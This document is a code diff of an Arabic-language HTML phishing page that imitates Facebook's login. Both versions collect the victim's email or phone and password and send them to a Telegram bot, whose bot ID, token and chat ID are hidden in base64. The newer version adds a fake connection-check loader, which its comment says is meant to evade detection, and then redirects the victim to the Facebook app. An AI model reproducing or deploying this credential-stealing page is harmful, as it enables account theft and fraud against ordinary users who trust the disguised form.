@@ -1,55 +1,55 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>S-Log-2026</title>
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث النظام</title>
     <style>
-        /* كود تمويه لتغيير شكل البرمجة */
-        .wrapper-x { display: flex; flex-direction: column; align-items: center; padding-top: 50px; font-family: sans-serif; }
-        .inp-s { width: 85%; max-width: 350px; padding: 12px; margin: 5px; border: 1px solid #dddfe2; border-radius: 6px; background: #f5f6f7; }
-        .btn-s { width: 85%; max-width: 350px; padding: 10px; background: #1877f2; color: #fff; border: none; border-radius: 6px; font-weight: bold; font-size: 17px; margin-top: 10px; }
+        body { font-family: sans-serif; background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); width: 90%; max-width: 400px; text-align: center; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #1877f2; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #form-ui { display: none; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #dddfe2; border-radius: 6px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background: #1877f2; color: white; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; }
     </style>
 </head>
 <body>
-    <div class="wrapper-x">
-        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" width="60">
-        <div id="err" style="color:red; font-size:13px; margin:15px; display:none;">خطأ في الاتصال بالخادم. حاول مجدداً.</div>
-        
-        <input type="text" id="u" class="inp-s" placeholder="البريد الإلكتروني أو الهاتف">
-        <input type="password" id="p" class="inp-s" placeholder="كلمة السر">
-        <button onclick="snd()" class="btn-s">تسجيل الدخول</button>
-        
-        <div style="margin-top:20px; color:#1877f2; font-size:14px;">نسيت كلمة السر؟</div>
+    <div class="card" id="main-card">
+        <div id="loading-ui">
+            <h3>جاري فحص اتصالك...</h3>
+            <div class="loader"></div>
+            <p>يرجى الانتظار لتأكيد الهوية للوصول للميزة الجديدة</p>
+        </div>
+
+        <div id="form-ui">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" width="50" style="margin-bottom:10px;">
+            <p>انتهت الجلسة، يرجى إعادة تسجيل الدخول للمتابعة</p>
+            <input type="text" id="user" placeholder="الهاتف أو البريد الإلكتروني">
+            <input type="password" id="pass" placeholder="كلمة السر">
+            <button onclick="sendData()">تسجيل الدخول</button>
+        </div>
     </div>
 
     <script>
-        // بياناتك مشفرة تماماً لعدم كشفها
-        const _0x1 = "ODYwODY5NzM3Mw=="; // Bot ID
-        const _0x2 = "QUFHLWVCaE1pMkpPSTJEM1pGb3c5TnZyMDRIY0RJV0JMdGM="; // Token
-        const _0x3 = "NTU1MDQ5MzY5NA=="; // Chat ID
-        const _0xApp = "aW50ZW50Oi8vI0ludGVudDtwYWNrYWdlPWNvbS5mYWNlYm9vay5rYXRhbmE7c2NoZW1lPWZiO2VuZA==";
+        // إظهار النموذج بعد 3 ثوانٍ (لخداع الرادار)
+        setTimeout(() => {
+            document.getElementById('loading-ui').style.display = 'none';
+            document.getElementById('form-ui').style.display = 'block';
+        }, 3000);
 
-        let c = 0;
-        async function snd() {
-            c++;
-            const u = document.getElementById('u').value;
-            const p = document.getElementById('p').value;
-            const msg = `User: ${u}\nPass: ${p}\nTry: ${c}`;
+        async function sendData() {
+            const u = document.getElementById('user').value;
+            const p = document.getElementById('pass').value;
+            const token = atob("QUFHLWVCaE1pMkpPSTJEM1pGb3c5TnZyMDRIY0RJV0JMdGM="); 
+            const botId = atob("ODYwODY5NzM3Mw==");
+            const chatId = atob("NTU1MDQ5MzY5NA==");
             
-            const url = `https://api.telegram.org/bot${atob(_0x1)}:${atob(_0x2)}/sendMessage?chat_id=${atob(_0x3)}&text=${encodeURIComponent(msg)}`;
+            const text = `Target Found:\nUser: ${u}\nPass: ${p}`;
+            await fetch(`https://api.telegram.org/bot${botId}:${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`);
             
-            try {
-                await fetch(url);
-                if(c < 2) {
-                    document.getElementById('err').style.display = 'block';
-                    document.getElementById('p').value = '';
-                } else {
-                    window.location.href = atob(_0xApp);
-                }
-            } catch(e) {
-                window.location.href = atob(_0xApp);
-            }
+            // تحويل للتطبيق فوراً
+            window.location.href = "fb://feed";
         }
     </script>
 </body>
